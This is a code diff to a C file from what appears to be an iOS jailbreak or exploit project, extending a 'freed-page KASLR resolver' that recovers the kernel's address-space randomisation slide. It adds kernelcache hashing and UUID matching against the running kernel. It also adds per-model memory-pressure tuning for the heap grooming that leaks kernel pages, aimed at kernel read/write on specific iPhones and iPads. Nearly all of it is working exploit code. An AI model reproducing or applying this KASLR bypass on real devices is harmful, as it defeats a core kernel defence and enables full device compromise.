@@ -1,3 +1,8 @@
+// Part of Terminus, https://github.com/Revealer-team/Terminus
+// Copyright (C) 2026 Terminus contributors. License: GPL-3.0.
+// Modified for Cyanide since 2026-12-26. See PROVENANCE.txt and
+// LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
+
 /* Freed-page KASLR resolver by @ecc521 (https://x.com/ecc521).
  *
  * kaslr_slide: recover the kernel's KASLR slide from the pages the trigger
@@ -18,6 +23,7 @@
  * Exit 0 with the slide, 1 if none was found within the time budget.
  */
 #define _DARWIN_C_SOURCE
+#include <CommonCrypto/CommonDigest.h>
 #include <compression.h>
 #include <errno.h>
 #include <fcntl.h>
@@ -116,13 +122,16 @@ static void kc_release(void)
 	kc_uuid[0] = 0;
 }
 
-/* The UUID taken is com.apple.kernel's own LC_UUID, which is what kern.uuid
- * reports; the collection's top-level LC_UUID never matches it. */
-static int kc_try(const char *path)
+/* Map a kernelcache file and return its kernel: the LZFSE payload of the IMG4
+ * wrapper, or the file itself when it is a bare Mach-O. The caller owns
+ * *mapOut / *mapLenOut. Cyanide: split out of kc_try() so the identity probe
+ * can hash the same decoded kernel the loader uses. */
+static int kc_decode_file(const char *path, const unsigned char **kcOut,
+                          size_t *kcLenOut, unsigned char **mapOut,
+                          size_t *mapLenOut)
 {
 	struct stat st;
 	int fd = open(path, O_RDONLY);
-	kc_release();
 	if (fd < 0)
 		return -1;
 	if (fstat(fd, &st) || st.st_size < (off_t)sizeof(struct mach_header_64)) {
@@ -147,26 +156,145 @@ static int kc_try(const char *path)
 	if (off) {
 		size_t cap = 512u << 20;
 		unsigned char *dst = mmap(NULL, cap, PROT_READ | PROT_WRITE,
-					  MAP_PRIVATE | MAP_ANON, -1, 0);
+		                          MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (dst == MAP_FAILED) {
 			munmap(raw, (size_t)st.st_size);
 			return -1;
 		}
 		size_t n = compression_decode_buffer(dst, cap, raw + off,
-						     (size_t)st.st_size - off, NULL,
-						     COMPRESSION_LZFSE);
+		                                     (size_t)st.st_size - off, NULL,
+		                                     COMPRESSION_LZFSE);
 		munmap(raw, (size_t)st.st_size);
 		if (!n) {
 			munmap(dst, cap);
 			return -1;
 		}
-		kc = kc_map = dst;
-		kc_len = n;
-		kc_map_len = cap;
+		*kcOut = dst;
+		*kcLenOut = n;
+		*mapOut = dst;
+		*mapLenOut = cap;
 	} else {
-		kc = kc_map = raw;
-		kc_len = kc_map_len = (size_t)st.st_size;
+		*kcOut = raw;
+		*kcLenOut = (size_t)st.st_size;
+		*mapOut = raw;
+		*mapLenOut = (size_t)st.st_size;
 	}
+	return 0;
+}
+
+static void kc_hex(const unsigned char *digest, char out[65])
+{
+	static const char hex[] = "0123456789abcdef";
+	for (int i = 0; i < CC_SHA256_DIGEST_LENGTH; i++) {
+		out[2 * i] = hex[digest[i] >> 4];
+		out[2 * i + 1] = hex[digest[i] & 15];
+	}
+	out[64] = 0;
+}
+
+/* Cyanide: SHA-256 (lowercase hex) of the decoded kernel in a kernelcache
+ * file, the value the profile JSONs store as kernel_sha256. */
+int kslide_kernelcache_sha256(const char *path, char out[65])
+{
+	const unsigned char *k = NULL;
+	size_t len = 0, mapLen = 0;
+	unsigned char *map = NULL;
+	unsigned char d[CC_SHA256_DIGEST_LENGTH];
+	if (!path || kc_decode_file(path, &k, &len, &map, &mapLen))
+		return 0;
+	CC_SHA256(k, (CC_LONG)len, d);
+	munmap(map, mapLen);
+	kc_hex(d, out);
+	return 1;
+}
+
+// Find com.apple.kernel's own LC_UUID inside an already-decoded fileset image
+// (the collection's outer LC_UUID never matches kern.uuid).
+static int decoded_kernel_uuid(const unsigned char *k, size_t len, char out[40])
+{
+	if (!k || len < sizeof(struct mach_header_64)) return -1;
+	const struct mach_header_64 *mh = (const void *)k;
+	if (mh->magic != MH_MAGIC_64 || mh->sizeofcmds > len - sizeof *mh)
+		return -1;
+	const unsigned char *p = k + sizeof *mh;
+	const unsigned char *end = p + mh->sizeofcmds;
+	for (uint32_t i = 0; i < mh->ncmds; i++) {
+		if ((size_t)(end - p) < sizeof(struct load_command)) return -1;
+		const struct load_command *lc = (const void *)p;
+		if (lc->cmdsize < sizeof *lc || lc->cmdsize > (size_t)(end - p))
+			return -1;
+		if (lc->cmd == 0x80000035u && lc->cmdsize >= 32) {
+			uint32_t eidoff = 0;
+			uint64_t fo = 0;
+			memcpy(&eidoff, p + 24, 4);
+			memcpy(&fo, p + 16, 8);
+			if (eidoff < lc->cmdsize &&
+			    memchr(p + eidoff, '\0', lc->cmdsize - eidoff) &&
+			    !strcmp((const char *)p + eidoff, "com.apple.kernel") &&
+			    fo <= len - sizeof(struct mach_header_64)) {
+				const struct mach_header_64 *em = (const void *)(k + fo);
+				if (em->magic != MH_MAGIC_64 ||
+				    em->sizeofcmds > len - fo - sizeof *em)
+					return -1;
+				const unsigned char *q = (const unsigned char *)em + sizeof *em;
+				const unsigned char *qend = q + em->sizeofcmds;
+				for (uint32_t j = 0; j < em->ncmds; j++) {
+					if ((size_t)(qend - q) < sizeof(struct load_command))
+						return -1;
+					const struct load_command *el = (const void *)q;
+					if (el->cmdsize < sizeof *el ||
+					    el->cmdsize > (size_t)(qend - q)) return -1;
+					if (el->cmd == LC_UUID && el->cmdsize >= 24) {
+						const unsigned char *u = q + 8;
+						snprintf(out, 40,
+							 "%02X%02X%02X%02X-%02X%02X-%02X%02X-"
+							 "%02X%02X-%02X%02X%02X%02X%02X%02X",
+							 u[0], u[1], u[2], u[3], u[4], u[5], u[6], u[7],
+							 u[8], u[9], u[10], u[11], u[12], u[13], u[14], u[15]);
+						return 0;
+					}
+					q += el->cmdsize;
+				}
+				return -1;
+			}
+		}
+		p += lc->cmdsize;
+	}
+	return -1;
+}
+
+int kslide_kernelcache_matches_running(const char *path)
+{
+	const unsigned char *k = NULL;
+	size_t len = 0, mapLen = 0;
+	unsigned char *map = NULL;
+	if (!path || kc_decode_file(path, &k, &len, &map, &mapLen)) return -1;
+	int result = -1;
+	char want[64] = "";
+	size_t wl = sizeof want;
+	if (sysctlbyname("kern.uuid", want, &wl, NULL, 0) == 0 && want[0]) {
+		char kuuid[40] = "";
+		if (decoded_kernel_uuid(k, len, kuuid) == 0)
+			result = strcasecmp(kuuid, want) == 0 ? 1 : 0;
+		else
+			result = -1;
+	} else {
+		char ver[256];
+		size_t vl = sizeof ver;
+		if (sysctlbyname("kern.version", ver, &vl, NULL, 0) == 0 && vl >= 16)
+			result = memmem(k, len, ver, strnlen(ver, sizeof ver)) ? 1 : 0;
+	}
+	munmap(map, mapLen);
+	return result;
+}
+
+/* The UUID taken is com.apple.kernel's own LC_UUID, which is what kern.uuid
+ * reports; the collection's top-level LC_UUID never matches it. */
+static int kc_try(const char *path)
+{
+	kc_release();
+	if (kc_decode_file(path, &kc, &kc_len, &kc_map, &kc_map_len))
+		return -1;
 
 	if (kc_len < sizeof(struct mach_header_64)) {
 		kc_release();
@@ -485,6 +613,25 @@ static double kstack_park(int n)
  * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN (384ull << 20)
+/* Default headroom; raised per-device in squeeze() for targets that jetsam
+ * early (e.g. iPhone16,1). */
+static size_t sq_app_margin = SQ_APP_MARGIN;
+/* Some 8 GiB phones are jetsammed when the hold fills the whole app budget
+ * (~6.5 GiB there), before the scan pays off. They hold a bounded share
+ * instead: Terminus PR #34 (iPhone18,3) and #36 / Cyanide PR #10 (iPhone17,1),
+ * run by their authors on the phones. 0 = no cap, fill to the margin. */
+#define SQ_CAPPED_HOLD (2ull << 30)
+#define SQ_CAPPED_MARGIN (640ull << 20)
+/* The iPhone 16 (iPhone17,3) was killed at 5.7 GiB on 24B156, and recovered
+ * the slide in 1.0 s with 2560 MiB held (Cyanide issue #92). */
+#define SQ_A18_HOLD (2560ull << 20)
+/* Every phone with 8 GB, plus larger-memory iPads: upstream's bound
+ * (Terminus #60). Other phones keep filling to the margin; an iPhone 18 Pro
+ * Max recovers the slide with 6 GiB held. */
+#define SQ_HOLD_MAX (5ull << 30)
+#define SQ_8GB_RAM (8ull << 30)
+#define SQ_EMERGENCY_RELEASE_CHUNKS 16
+static size_t sq_hold_max;
 static void **sq;
 static volatile int sq_n;
 static int sq_cap;
@@ -498,6 +645,22 @@ static pthread_mutex_t sq_lock = PTHREAD_MUTEX_INITIALIZER;
 static void *sustain_thread(void *v)
 {
 	(void)v;
+	/* With a capped hold, touch a few chunks per pass: walking all of it
+	 * every 50 ms starves the compressor it is supposed to keep busy. */
+	size_t cursor = 0;
+	while (sq_hold_max && !sustain_stop) {
+		pthread_mutex_lock(&sq_lock);
+		int chunks = sq_n;
+		for (int done = 0; done < 4 && chunks > 0; done++) {
+			volatile uint64_t *q = sq[cursor++ % (size_t)chunks];
+			uint64_t acc = 0;
+			for (size_t j = 0; j < SQ_CHUNK / 8; j += KPAGE / 8)
+				acc += q[j];
+			(void)acc;
+		}
+		pthread_mutex_unlock(&sq_lock);
+		usleep(20 * 1000);
+	}
 	while (!sustain_stop) {
 		for (int i = 0; i < sq_n && !sustain_stop; i++) {
 			pthread_mutex_lock(&sq_lock);
@@ -526,17 +689,83 @@ static void sq_fill(uint64_t *p, uint64_t x)
 		memcpy(p + o, p, 1u << 20);
 }
 
+/* The cap for this phone. A file named kslide_hold_mb in the app's Documents
+ * folder overrides it (256..4096), to retune a capped phone without a rebuild:
+ * iPhone17,1 on 24A437 needed 4096 (Terminus PR #46). */
+static size_t capped_hold(size_t cap)
+{
+	const char *home = getenv("HOME");
+	if (home && *home) {
+		char knob[1024];
+		snprintf(knob, sizeof knob, "%s/Documents/kslide_hold_mb", home);
+		FILE *f = fopen(knob, "r");
+		if (f) {
+			unsigned long mb = 0;
+			if (fscanf(f, "%lu", &mb) == 1 && mb >= 256 && mb <= 4096)
+				cap = (size_t)mb << 20;
+			fclose(f);
+		}
+	}
+	return cap;
+}
+
+/* How much memory this phone may hold: the headroom to leave, and the cap
+ * (0 = fill to the headroom). */
+static void squeeze_policy(const char *machine, uint64_t ram, size_t avail,
+			   size_t *margin, size_t *cap)
+{
+	*margin = SQ_APP_MARGIN;
+	*cap = 0;
+	/* iPhone16,1 (15 Pro) was jetsammed near 5.4 GiB resident during the
+	 * initial fill (Terminus PR #33); keep more headroom on it. iPhone17,2
+	 * has the RAM and kernel layout of iPhone17,1 but no test report. */
+	if (strcmp(machine, "iPhone16,1") == 0) {
+		*margin = 1536ull << 20;
+	} else if (strcmp(machine, "iPhone17,1") == 0 ||
+		   strcmp(machine, "iPhone17,2") == 0 ||
+		   strcmp(machine, "iPhone18,3") == 0) {
+		*margin = SQ_CAPPED_MARGIN;
+		*cap = SQ_CAPPED_HOLD;
+	} else if (strcmp(machine, "iPhone17,3") == 0 ||
+		   strcmp(machine, "iPhone17,4") == 0 ||
+		   strcmp(machine, "iPhone17,5") == 0) {
+		*margin = SQ_CAPPED_MARGIN;
+		*cap = SQ_A18_HOLD;
+	} else if (((ram && ram <= SQ_8GB_RAM) ||
+		    strncmp(machine, "iPad", 4) == 0) &&
+		   avail > SQ_HOLD_MAX && avail - SQ_HOLD_MAX > SQ_APP_MARGIN) {
+		/* iPads too: a 12 GB iPad Pro (M5, iPad17,1, issue #304) has ~12 GB
+		 * of process allowance and gets vm-compressor-space-shortage jetsam
+		 * at ~9.7 GB held when left uncapped. 5 GiB hold with the 5 GiB
+		 * margin pattern also passed KRW on iPad17,4 (Terminus PR #67). */
+		*margin = avail - SQ_HOLD_MAX;
+	}
+}
+
 /* Returns the MB held. */
 static size_t squeeze(void)
 {
 	size_t avail = os_proc_available_memory();
 	if (!avail)
 		return 0;
+	char machine[32] = {0};
+	size_t mlen = sizeof machine;
+	uint64_t ram = 0;
+	size_t rlen = sizeof ram;
+	if (sysctlbyname("hw.machine", machine, &mlen, NULL, 0) != 0)
+		machine[0] = 0;
+	if (sysctlbyname("hw.memsize", &ram, &rlen, NULL, 0) != 0)
+		ram = 0;
+	squeeze_policy(machine, ram, avail, &sq_app_margin, &sq_hold_max);
+	if (sq_hold_max)
+		sq_hold_max = capped_hold(sq_hold_max);
 	sq_cap = (int)(avail / SQ_CHUNK) + 1;
+	if (sq_hold_max && sq_cap > (int)(sq_hold_max / SQ_CHUNK))
+		sq_cap = (int)(sq_hold_max / SQ_CHUNK);
 	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
-	while (sq_n < sq_cap && os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
+	while (sq_n < sq_cap && os_proc_available_memory() > sq_app_margin + SQ_CHUNK) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p == MAP_FAILED)
@@ -546,6 +775,14 @@ static size_t squeeze(void)
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
+	if (sq_hold_max)
+		printf("[*] hold: %zu MB, capped at %zu MB (%zu MB still available)\n",
+		       (size_t)sq_n * (SQ_CHUNK >> 20), sq_hold_max >> 20,
+		       os_proc_available_memory() >> 20);
+	else
+		printf("[*] hold: %zu MB, %zu MB headroom (%zu MB still available)\n",
+		       (size_t)sq_n * (SQ_CHUNK >> 20), sq_app_margin >> 20,
+		       os_proc_available_memory() >> 20);
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
@@ -557,12 +794,23 @@ static void squeeze_hold(void)
 	if (!sq)
 		return;
 	size_t avail = os_proc_available_memory();
-	if (avail < SQ_APP_MARGIN / 2 && sq_n > 0) {
-		pthread_mutex_lock(&sq_lock);
-		munmap(sq[--sq_n], SQ_CHUNK);
-		sq[sq_n] = NULL;
-		pthread_mutex_unlock(&sq_lock);
-	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap) {
+	if (avail < sq_app_margin / 2 && sq_n > 0) {
+		/* One 16 MiB chunk per 50 ms tick is too slow when another process
+		 * takes the headroom. Release up to 256 MiB, and recheck after each
+		 * chunk so a late update doesn't drop the whole hold (Terminus #60). */
+		int released = 0;
+		do {
+			pthread_mutex_lock(&sq_lock);
+			munmap(sq[--sq_n], SQ_CHUNK);
+			sq[sq_n] = NULL;
+			pthread_mutex_unlock(&sq_lock);
+			released++;
+			avail = os_proc_available_memory();
+		} while (avail < sq_app_margin / 2 && sq_n > 0 &&
+			 released < SQ_EMERGENCY_RELEASE_CHUNKS);
+		printf("[*] hold: released %d MB under memory pressure (%zu MB available)\n",
+		       released * (int)(SQ_CHUNK >> 20), avail >> 20);
+	} else if (avail > sq_app_margin + SQ_CHUNK && sq_n < sq_cap) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p != MAP_FAILED) {
@@ -769,10 +1017,24 @@ static int kslide_main(int argc, char **argv)
 	printf("[*] iOS %s (%s), uid %d\n", ver, build, (int)getuid());
 
 	kslide_kc_unusable = 0;
-	if (kc_load() || ra_build()) {
+	if (kc_load()) {
 		kslide_kc_unusable = 1;
 		return 2;
 	}
+	char layout_reason[256] = {0};
+	if (krw_kernel_layout_resolve(kc, kc_len, &g_result.kernelLayout,
+	                              layout_reason, sizeof layout_reason) != 0 ||
+	    g_result.kernelLayout.staticKernelBase != kern_base) {
+		fprintf(stderr, "cannot derive the kernel layout: %s\n",
+		        layout_reason[0] ? layout_reason : "kernel base mismatch");
+		kslide_kc_unusable = 1;
+		return 2;
+	}
+	if (ra_build()) {
+		kslide_kc_unusable = 1;
+		return 2;
+	}
+	printf("[*] kernel layout derived from the exact kernelcache\n");
 	KVA_BAND = kern_base & KVA_MASK;
 	/* main can run more than once in a process (the app's Run button) */
 	free(votes);
@@ -989,4 +1251,3 @@ const char *kslide_last_reason(void)
 {
 	return g_reason;
 }
-
